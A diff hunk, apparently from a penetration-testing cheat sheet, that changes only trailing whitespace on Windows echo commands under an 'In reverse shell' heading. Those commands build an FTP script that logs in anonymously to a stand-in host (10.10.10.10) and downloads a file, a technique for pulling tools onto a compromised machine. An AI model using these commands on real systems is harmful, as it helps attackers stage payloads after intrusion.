@@ -124,12 +124,12 @@ OR
 
 ###### In reverse shell
 
-`echo open 10.10.10.10 > ftp.txt`
-`echo USER anonymous >> ftp.txt`
-`echo ftp >> ftp.txt`
-`echo bin >> ftp.txt`
-`echo GET file >> ftp.txt`
-`echo bye >> ftp.txt`
+`echo open 10.10.10.10 > ftp.txt`    
+`echo USER anonymous >> ftp.txt`    
+`echo ftp >> ftp.txt`    
+`echo bin >> ftp.txt`    
+`echo GET file >> ftp.txt`    
+`echo bye >> ftp.txt`    
 
 ###### Execute
 
